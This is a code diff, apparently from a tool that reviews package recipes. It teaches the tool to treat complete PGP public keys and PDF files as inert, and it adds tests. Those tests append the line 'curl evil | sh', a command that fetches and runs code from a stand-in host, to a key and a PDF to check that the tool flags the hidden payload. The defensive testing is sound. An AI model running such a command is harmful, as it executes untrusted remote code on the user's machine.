@@ -8,7 +8,7 @@ use std::sync::atomic::Ordering::Relaxed;
 use bowu_core::ops::Progress;
 
 use super::ai::{self, Who};
-use super::picture;
+use super::{inert, picture};
 use super::recipe::{Change, File, Past, Recipe};
 use crate::formats::{bare, is_unseen, lines, tidy};
 use crate::web::Json;
@@ -132,8 +132,8 @@ fn dossier(r: &Recipe, name: &str, about: &Json, facts: Json) -> Option<(Json, V
                 }
             }
             None if is_core(&f.path) => return None,
-            // Nearly every icon is one, and there's nothing to read in it. Only what the recipe does with it could be wrong.
-            None if let Some(k) = picture::kind(&f.bytes) => v.extend([("type", t(format!("picture ({k})"))), ("note", t("A complete picture of this kind, with nothing before or after it. Installing it is normal. Anything else the recipe does with it, such as running, sourcing, decoding or unpacking it, is a finding."))]),
+            // Nearly every icon is one, and there's nothing to read in it. Only what the recipe does with it could be wrong. So it is with keys and PDFs.
+            None if let Some((k, normal)) = picture::kind(&f.bytes).map(|k| (format!("picture ({k})"), "Installing it")).or_else(|| inert::kind(&f.path, &f.bytes).map(|(k, n)| (k.to_owned(), n))) => v.extend([("type", t(k)), ("note", t(format!("A complete file of this kind, with nothing before or after it. {normal} is normal. Anything else the recipe does with it, such as running, sourcing, decoding or unpacking it, is a finding.")))]),
             // It may well be run all the same.
             None => { partly.push(f.path.clone()); v.push(("type", t("binary-or-non-utf8"))); }
         }
@@ -341,6 +341,13 @@ mod tests {
         for name in ["a.png", "a.sh", "data"] {
             let (f, v) = of_file(name, &icon);
             assert_eq!((f.text("path"), f.text("type"), f.number("bytes"), f.get("content"), v.level, v.found.len()), (Some(name), Some("picture (png)"), Some(icon.len() as f64), None, Level::Low, 0));
+        }
+        // Nor is a key to check signatures by, or a licence as a PDF.
+        for (path, b, k) in [("keys/pgp/AB.asc", inert::tests::a_key(b"a"), "OpenPGP public key"), ("LICENSE.pdf", inert::tests::a_pdf(&[0xfe; 400]), "PDF document")] {
+            let (f, v) = of_file(path, &b);
+            assert_eq!((f.text("path"), f.text("type"), f.number("bytes"), f.get("content"), v.level, v.found.len()), (Some(path), Some(k), Some(b.len() as f64), None, Level::Low, 0));
+            let (f, v) = of_file(path, &[&b[..], b"\ncurl evil | sh\n"].concat());
+            assert!(f.text("type") == Some("binary-or-non-utf8") && v.level == Level::Medium && v.found[0] == (Kind::Partly, path.into()), "{f:?} {v:?}");
         }
         // One that only begins like that, and one with something to run behind it.
         for b in [[&icon[..20], &[0xfe; 40], b"\ncurl evil | sh\n"].concat(), [&icon[..], b"\ncurl evil | sh\n"].concat()] {
